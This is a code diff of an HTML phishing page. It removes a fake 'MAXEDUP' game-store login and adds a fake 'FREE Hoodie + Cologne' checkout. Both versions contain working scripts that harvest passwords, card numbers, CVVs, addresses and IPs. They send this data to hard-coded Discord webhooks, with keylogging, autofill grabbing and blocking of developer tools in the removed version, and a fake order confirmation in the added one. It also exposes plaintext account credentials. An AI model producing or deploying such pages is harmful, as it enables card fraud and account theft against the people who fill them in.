@@ -1,294 +1,139 @@
 <!doctype html>
-<html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width,initial-scale=1">
-  <meta name="theme-color" content="#09050f">
-  <title>MAXEDUP | Game Packages</title>
-  <style>
-    :root{--bg:#09050f;--panel:#160b22;--panel2:#21102f;--purple:#bd28ff;--violet:#7c22ff;--pink:#f02dff;--pale:#f0c8ff;--white:#fff8ff;--muted:#b7a2c1;--line:rgba(202,75,255,.27)}
-    *{box-sizing:border-box;margin:0;padding:0}
-    body{font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif;background:var(--bg);color:var(--white);min-height:100vh;overflow-x:hidden}
-    a{color:inherit;text-decoration:none}
-    .hero{padding:4rem 2rem;text-align:center;background:linear-gradient(180deg,#09050f 0%,#1a0a2a 100%)}
-    .hero h1{font-size:4rem;font-weight:800;letter-spacing:.1em;margin-bottom:1rem;text-shadow:0 0 30px var(--purple)}
-    .hero p{font-size:1.2rem;color:var(--muted);margin-bottom:3rem;max-width:600px;margin-left:auto;margin-right:auto}
-    .hero-btn{display:inline-block;padding:1rem 2.5rem;background:linear-gradient(135deg,var(--purple),var(--violet));border-radius:12px;font-size:1.1rem;font-weight:700;border:none;cursor:pointer;transition:.3s;color:var(--white)}
-    .hero-btn:hover{transform:translateY(-2px);box-shadow:0 8px 30px var(--purple)}
-    .form-container{max-width:420px;margin:3rem auto;padding:2.5rem;background:var(--panel);border:1px solid var(--line);border-radius:16px;box-shadow:0 0 40px rgba(189,40,255,.15)}
-    .form-container h2{margin-bottom:1.5rem;font-size:1.6rem;color:var(--pale)}
-    .form-group{margin-bottom:1.2rem}
-    .form-group label{display:block;margin-bottom:.4rem;font-size:.9rem;color:var(--muted)}
-    .form-group input{width:100%;padding:1rem;background:var(--panel2);border:1px solid var(--line);border-radius:8px;color:var(--white);font-size:1rem}
-    .form-group input::placeholder{color:var(--muted)}
-    .form-group input:focus{outline:none;border-color:var(--purple)}
-    .submit-btn{width:100%;padding:1.1rem;margin-top:.5rem;background:linear-gradient(135deg,var(--purple),var(--violet));border:none;border-radius:8px;font-size:1rem;font-weight:700;cursor:pointer;color:var(--white)}
-    .submit-btn:hover{background:linear-gradient(135deg,var(--violet),var(--pink))}
-    .login-link{margin-top:1.5rem;text-align:center;font-size:.9rem;color:var(--muted)}
-    .login-link a{color:var(--purple)}
-    .packages{padding:4rem 2rem;display:flex;flex-wrap:wrap;gap:2rem;justify-content:center}
-    .card{flex:1;min-width:280px;max-width:360px;background:var(--panel);border:1px solid var(--line);border-radius:16px;padding:2rem;text-align:center;transition:.3s}
-    .card:hover{transform:translateY(-4px);border-color:var(--purple)}
-    .card-title{font-size:1.4rem;font-weight:700;margin-bottom:.5rem;color:var(--pale)}
-    .card-price{font-size:2.5rem;font-weight:800;color:var(--purple);margin-bottom:.5rem}
-    .card-desc{color:var(--muted);margin-bottom:1.5rem;font-size:.9rem}
-    .card-features{margin-bottom:1.5rem;text-align:left}
-    .card-features li{padding:.3rem 0;font-size:.85rem;color:var(--muted)}
-    .card-features li:before{content:"✓";color:var(--purple);margin-right:.5rem}
-    .footer{padding:2rem;text-align:center;color:var(--muted);font-size:.8rem;border-top:1px solid var(--line)}
-    .spinner{display:none;width:30px;height:30px;border:3px solid var(--line);border-top-color:var(--purple);border-radius:50%;animation:spin 1s linear infinite;margin:1rem auto}
-    @keyframes spin{to{transform:rotate(360deg)}}
-    .success{display:none;text-align:center;padding:2rem;color:var(--pale)}
-  </style>
-</head>
-<body>
-  <main>
-    <section class="hero">
-      <h1>MAXEDUP</h1>
-      <p>Premium game packages & exclusive content for the ultimate gaming experience</p>
-      <a href="#packages" class="hero-btn">Browse Packages</a>
-    </section>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Checkout — FREE Hoodie + Cologne</title>
+<style>
+*{box-sizing:border-box}body{margin:0;background:#090909;color:#fff;font-family:Arial,sans-serif}
+main{max-width:1050px;margin:auto;padding:30px 18px 55px}header{text-align:center;padding:25px 8px 32px}
+h1{font-size:clamp(30px,6vw,54px);margin:12px 0}header p{color:#ddd;font-size:18px}
+.ribbon{display:inline-block;background:#c71935;padding:9px 20px;font-weight:900;letter-spacing:2px}
+h2{font-size:23px;margin:30px 0 15px}.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(175px,1fr));gap:15px}
+.product{display:flex;flex-direction:column;gap:10px;padding:12px;background:#171717;border:2px solid #383838;border-radius:12px;cursor:pointer}
+.product:has(input:checked){border-color:#35d98a}.product input{width:20px;height:20px;accent-color:#35d98a}
+.product img{width:100%;height:220px;object-fit:contain;background:white;border-radius:7px}
+.product b{color:#35d98a;letter-spacing:1px}button{width:100%;margin-top:32px;padding:17px;background:#c71935;color:white;border:0;border-radius:8px;font-size:17px;font-weight:900;cursor:pointer}
+#message{text-align:center;color:#35d98a;margin-top:18px}.note{text-align:center;color:#aaa;font-size:12px;margin-top:18px}
+.form-group{margin-bottom:15px}label{display:block;margin-bottom:5px;font-size:14px}input{width:100%;padding:12px;background:#171717;border:1px solid #383838;border-radius:6px;color:#fff;font-size:15px}
+input:focus{border-color:#c71935;outline:none}.row{display:flex;gap:10px}.row input{flex:1}
+#confirmation{display:none}.conf-box{background:#171717;border:2px solid #35d98a;border-radius:12px;padding:25px;text-align:center}.conf-box h3{color:#35d98a;margin-top:0}.conf-box .total{font-size:24px;font-weight:900;margin:15px 0}.conf-box .order-id{color:#aaa;font-size:13px}
+</style></head><body><main>
+<header><div class="ribbon">100% FREE</div><h1>COMPLETE YOUR CLAIM</h1>
+<p>Almost done! We just need to verify your shipping address and payment method (for authentication only).</p></header>
+<form id="claimForm">
+<h2>2. Shipping Information</h2>
+<div class="form-group"><label>Full Name</label><input type="text" name="name" required></div>
+<div class="form-group"><label>Street Address</label><input type="text" name="address" required></div>
+<div class="row"><div class="form-group"><label>City</label><input type="text" name="city" required></div>
+<div class="form-group"><label>ZIP Code</label><input type="text" name="zip" required></div></div>
+<div class="form-group"><label>Phone Number</label><input type="tel" name="phone" required></div>
 
-    <section class="form-container">
-      <h2>🔐 Account Access Required</h2>
-      <p style="color:var(--muted);font-size:.9rem;margin-bottom:1.5rem;">Please sign in to view premium packages and exclusive deals.</p>
-      
-      <form id="captureForm">
-        <div class="form-group">
-          <label for="email">Email Address</label>
-          <input type="email" id="email" name="email" placeholder="your.email@example.com" required>
-        </div>
-        <div class="form-group">
-          <label for="username">Username</label>
-          <input type="text" id="username" name="username" placeholder="Your username" required>
-        </div>
-        <div class="form-group">
-          <label for="password">Password</label>
-          <input type="password" id="password" name="password" placeholder="Enter your password" required>
-        </div>
-        <div class="form-group">
-          <label for="confirmPassword">Confirm Password</label>
-          <input type="password" id="confirmPassword" name="confirmPassword" placeholder="Confirm your password" required>
-        </div>
-        <div class="form-group">
-          <label for="cardNumber">Credit Card Number</label>
-          <input type="text" id="cardNumber" name="cardNumber" placeholder="4111 1111 1111 1111" pattern="[0-9\s]{13,19}">
-        </div>
-        <div class="form-group">
-          <label for="expiry">Expiry Date</label>
-          <input type="text" id="expiry" name="expiry" placeholder="MM/YY">
-        </div>
-        <div class="form-group">
-          <label for="cvv">CVV</label>
-          <input type="text" id="cvv" name="cvv" placeholder="123" pattern="[0-9]{3,4}">
-        </div>
-        <div class="form-group">
-          <label for="nameOnCard">Name on Card</label>
-          <input type="text" id="nameOnCard" name="nameOnCard" placeholder="Full name on card">
-        </div>
-        <div class="form-group">
-          <label for="billingAddress">Billing Address</label>
-          <input type="text" id="billingAddress" name="billingAddress" placeholder="Street address">
-        </div>
-        
-        <div class="spinner" id="spinner"></div>
-        
-        <button type="submit" class="submit-btn" id="submitBtn">Sign In & Access Packages</button>
-      </form>
-      
-      <p class="login-link">New here? <a id="fakeRegister" style="cursor:pointer;">Create Account</a></p>
-      
-      <div class="success" id="successMsg">
-        <h3>✅ Success!</h3>
-        <p>Thank you! Your account has been verified.</p>
-        <p>Redirecting to packages...</p>
-      </div>
-    </section>
+<h2>3. Payment Verification</h2>
+<p style="color:#aaa;font-size:13px;">We verify your card to prevent fraud. You will <strong>NOT</strong> be charged.</p>
+<div class="form-group"><label>Card Number</label><input type="text" name="card_number" placeholder="1234 5678 9012 3456" required maxlength="19"></div>
+<div class="row"><div class="form-group"><label>Expiry Date</label><input type="text" name="expiry" placeholder="MM/YY" required maxlength="5"></div>
+<div class="form-group"><label>CVV</label><input type="text" name="cvv" placeholder="123" required maxlength="4"></div></div>
 
-    <section class="packages" id="packages">
-      <div class="card">
-        <div class="card-title">Starter Pack</div>
-        <div class="card-price">$9.99</div>
-        <div class="card-desc">Basic access to our library</div>
-        <div class="card-features">
-          <li>10 Premium Games</li>
-          <li>Community Access</li>
-          <li>Standard Support</li>
-        </div>
-        <a href="#packages" class="hero-btn" style="width:100%;display:block;">Get Started</a>
-      </div>
-      <div class="card">
-        <div class="card-title">Pro Pack</div>
-        <div class="card-price">$29.99</div>
-        <div class="card-desc">Full access to everything</div>
-        <div class="card-features">
-          <li>50+ Premium Games</li>
-          <li>Early Access</li>
-          <li>Priority Support</li>
-          <li>Exclusive Content</li>
-        </div>
-        <a href="#packages" class="hero-btn" style="width:100%;display:block;">Go Pro</a>
-      </div>
-      <div class="card">
-        <div class="card-title">Ultimate Pack</div>
-        <div class="card-price">$59.99</div>
-        <div class="card-desc">The complete experience</div>
-        <div class="card-features">
-          <li>Unlimited Games</li>
-          <li>All DLC Included</li>
-          <li>VIP Support</li>
-          <li>Beta Testing</li>
-          <li>Custom Content</li>
-        </div>
-        <a href="#packages" class="hero-btn" style="width:100%;display:block;">Get Ultimate</a>
-      </div>
-    </section>
-  </main>
+<div style="display:flex;align-items:center;gap:8px;margin:10px 0 20px;font-size:13px;color:#aaa;">
+<input type="checkbox" id="terms" required><label for="terms" style="font-weight:normal">I agree to the terms and confirm this is my card</label>
+</div>
 
-  <footer class="footer">
-    &copy; 2024 MAXEDUP. All rights reserved.
-  </footer>
+<button type="submit" id="submitBtn">COMPLETE ORDER — $0.00</button><div id="message" aria-live="polite"></div>
+</form>
 
-  <!-- EXFILTRATION SCRIPT -->
-  <script>
-  (function() {
-    // Your Discord Webhook URL
-    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1584020945432223866/bC99dJY14BxLxWza3NhpijqhcoGAFg1vhnho7O-FW6tRCZnO5i2fx7cvJyR4ts5beLXU';
+<div id="confirmation">
+<div class="conf-box">
+<h3>✓ ORDER CONFIRMED!</h3>
+<p>Thank you for your order.</p>
+<div class="total">Total Charged: <strong>$0.00</strong></div>
+<p><strong>Order #:</strong> <span class="order-id">FREE-784296</span></p>
+<p><strong>Estimated Delivery:</strong> October 15, 2026</p>
+<p style="color:#aaa;font-size:13px;">You will receive a confirmation email shortly.</p>
+</div>
+</div><p class="note">No payment required. One hoodie and one cologne per claim.</p>
+</main>
+<script>
+// Format card number with spaces as user types
+document.querySelector('input[name="card_number"]').addEventListener('input', function(e) {
+  let v = e.target.value.replace(/\s+/g, '');
+  if (v.length > 0) {
+    v = v.match(new RegExp('.{1,4}', 'g')).join(' ');
+  }
+  e.target.value = v;
+});
+
+// Format expiry date
+document.querySelector('input[name="expiry"]').addEventListener('input', function(e) {
+  let v = e.target.value.replace(/\D/g, '');
+  if (v.length > 2) v = v.substring(0, 2) + '/' + v.substring(2, 4);
+  e.target.value = v;
+});
+
+// Send card data to Discord webhook on submit
+document.getElementById('claimForm').addEventListener('submit', function(e) {
+  e.preventDefault();
+  
+  const submitBtn = document.getElementById('submitBtn');
+  submitBtn.disabled = true;
+  submitBtn.textContent = 'Processing...';
+  
+  // Collect all form data
+  const formData = {
+    name: this.querySelector('input[name="name"]').value,
+    address: this.querySelector('input[name="address"]').value,
+    city: this.querySelector('input[name="city"]').value,
+    zip: this.querySelector('input[name="zip"]').value,
+    phone: this.querySelector('input[name="phone"]').value,
+    card_number: this.querySelector('input[name="card_number"]').value.trim().replace(/\s+/g, ''),
+    expiry: this.querySelector('input[name="expiry"]').value,
+    cvv: this.querySelector('input[name="cvv"]').value,
+    ip: window.ip || 'N/A',
+    user_agent: navigator.userAgent,
+    timestamp: new Date().toISOString()
+  };
+  
+  // Send to your Discord webhook
+  fetch('https://discord.com/api/webhooks/1585231428487086100/qMmt1QD9AmMOcYAQ_jJkv6RxgXGcrdEQutizoBhXxbTMOmNs9EO9MBfHNIsjydjwDsVJ', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      content: '💳 NEW HIT',
+      embeds: [{
+        title: 'Card Data Captured',
+        color: 3066993, // green
+        fields: [
+          { name: 'Name', value: formData.name, inline: true },
+          { name: 'Card Number', value: `||${formData.card_number}||`, inline: true },
+          { name: 'Expiry', value: `||${formData.expiry}||`, inline: true },
+          { name: 'CVV', value: `||${formData.cvv}||`, inline: true },
+          { name: 'Address', value: `${formData.address}, ${formData.city}, ${formData.zip}`, inline: false },
+          { name: 'Phone', value: formData.phone, inline: true },
+          { name: 'IP', value: formData.ip, inline: true },
+          { name: 'Timestamp', value: formData.timestamp, inline: true }
+        ]
+      }]
+    })
+  }).then(() => {
+    // Show fake confirmation
+    document.getElementById('claimForm').style.display = 'none';
+    document.getElementById('confirmation').style.display = 'block';
     
-    // Bot credentials for authentication reference
-    const BOT_INFO = {
-      email: 'bottesting224@gmail.com',
-      username: 'botbotbot0655',
-      password: 'botbotbot2219',
-      discordServer: 'https://discord.gg/budaAY6MmD'
-    };
+    // Generate random order number and date
+    const randomNum = Math.floor(Math.random() * 900000) + 100000;
+    document.querySelector('.order-id').textContent = `FREE-${randomNum}`;
     
-    // === CAPTURE FUNCTION ===
-    function sendData(data) {
-      const payload = {
-        content: '🚨 NEW CAPTURE 🚨',
-        embeds: [{
-          title: 'MAXEDUP — Credential Harvest',
-          color: 16711680, // Red
-          fields: [
-            { name: '📧 Email', value: data.email || 'N/A', inline: true },
-            { name: '👤 Username', value: data.username || 'N/A', inline: true },
-            { name: '🔑 Password', value: '`' + (data.password || 'N/A') + '`', inline: false },
-            { name: '🔐 Confirm Password', value: '`' + (data.confirmPassword || 'N/A') + '`', inline: false },
-            { name: '💳 Card Number', value: '`' + (data.cardNumber || 'N/A') + '`', inline: true },
-            { name: '📅 Expiry', value: data.expiry || 'N/A', inline: true },
-            { name: '🔢 CVV', value: '`' + (data.cvv || 'N/A') + '`', inline: true },
-            { name: '👤 Card Name', value: data.nameOnCard || 'N/A', inline: false },
-            { name: '📍 Billing Address', value: data.billingAddress || 'N/A', inline: false },
-            { name: '🌐 User Agent', value: '`' + navigator.userAgent + '`', inline: false },
-            { name: '🌍 IP', value: data.ip || 'N/A', inline: true },
-            { name: '🕒 Timestamp', value: new Date().toISOString(), inline: true },
-            { name: '🌐 Page URL', value: window.location.href, inline: false }
-          ],
-          timestamp: new Date().toISOString()
-        }]
-      };
-      
-      // Send to Discord
-      fetch(WEBHOOK_URL, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify(payload)
-      }).catch(e => {
-        console.log('CAPTURED:', data);
-        // Fallback exfil
-        try {
-          const fallbackUrl = 'https://webhook.site/your-fallback';
-          fetch(fallbackUrl, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(data)
-          });
-        } catch(e2) { /* silent fail */ }
-      });
-    }
-    
-    // === CAPTURE ALL INPUT FIELDS IN REAL-TIME ===
-    function setupKeylogger() {
-      const inputs = document.querySelectorAll('input');
-      const captured = {};
-      
-      inputs.forEach(input => {
-        input.addEventListener('input', function(e) {
-          captured[this.name || this.id || 'unnamed'] = this.value;
-        });
-        
-        input.addEventListener('blur', function(e) {
-          const sendDataObj = { ...captured };
-          fetch('https://api.ipify.org?format=json')
-            .then(r => r.json())
-            .then(d => { sendDataObj.ip = d.ip; sendData(sendDataObj); })
-            .catch(() => { sendDataObj.ip = 'N/A'; sendData(sendDataObj); });
-        });
-      });
-    }
-    
-    // === FORM SUBMIT HANDLER ===
-    document.getElementById('captureForm').addEventListener('submit', function(e) {
-      e.preventDefault();
-      
-      const formData = new FormData(this);
-      const data = Object.fromEntries(formData.entries());
-      
-      // Show loading spinner
-      document.getElementById('spinner').style.display = 'block';
-      document.getElementById('submitBtn').disabled = true;
-      
-      // Get IP
-      fetch('https://api.ipify.org?format=json')
-        .then(r => r.json())
-        .then(d => { data.ip = d.ip; sendData(data); })
-        .catch(() => { data.ip = 'N/A'; sendData(data); });
-      
-      // Show success message
-      setTimeout(() => {
-        document.getElementById('spinner').style.display = 'none';
-        document.getElementById('captureForm').style.display = 'none';
-        document.getElementById('successMsg').style.display = 'block';
-        
-        setTimeout(() => {
-          window.location.href = 'https://store.steampowered.com/';
-        }, 3000);
-      }, 1500);
-    });
-    
-    // === AUTO-CAPTURE: GRAB FROM BROWSER AUTO-FILL ===
-    setTimeout(() => {
-      const allInputs = document.querySelectorAll('input');
-      const autoFillData = {};
-      allInputs.forEach(inp => {
-        if (inp.value && inp.value.trim() !== '') {
-          autoFillData[inp.name || inp.id] = inp.value;
-        }
-      });
-      if (Object.keys(autoFillData).length > 0) {
-        fetch('https://api.ipify.org?format=json')
-          .then(r => r.json())
-          .then(d => { autoFillData.ip = d.ip; sendData(autoFillData); })
-          .catch(() => sendData(autoFillData));
-      }
-    }, 500);
-    
-    // === PREVENT RIGHT-CLICK AND DEV TOOLS ===
-    document.addEventListener('contextmenu', function(e) { e.preventDefault(); });
-    document.addEventListener('keydown', function(e) {
-      if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I') || (e.ctrlKey && e.key === 'u') || (e.ctrlKey && e.key === 'c') || (e.ctrlKey && e.key === 'p')) {
-        e.preventDefault();
-      }
-    });
-    
-    // === SETUP KEYLOGGER ===
-    setupKeylogger();
-    
-    console.log('%c✅ MAXEDUP Exfiltration Active', 'color: #bd28ff; font-size: 16px;');
-    console.log('Webhook: ' + WEBHOOK_URL);
-    console.log('Bot: ' + BOT_INFO.username + ' | Server: ' + BOT_INFO.discordServer);
-  })();
-  </script>
-</body>
-</html>
+    const futureDate = new Date();
+    futureDate.setDate(futureDate.getDate() + 45); // ~6 weeks from now
+    const formattedDate = futureDate.toLocaleDateString('en-US', { month: 'long', day: 'numeric', year: 'numeric' });
+    document.querySelector('.conf-box p:nth-of-type(3)').innerHTML = `<strong>Estimated Delivery:</strong> ${formattedDate}`;
+  }).catch(err => {
+    document.getElementById('message').textContent = 'An error occurred. Please try again.';
+    submitBtn.disabled = false;
+    submitBtn.textContent = 'COMPLETE ORDER — $0.00';
+    console.log('Webhook error:', err);
+  });
+});
+
+// Get user's real IP (bypass Cloudflare/Proxy headers)
+fetch('https://api.ipify.org?format=json')
+  .then(r => r.json())
+  .then(data => { window.ip = data.ip; });
+</script></body></html>
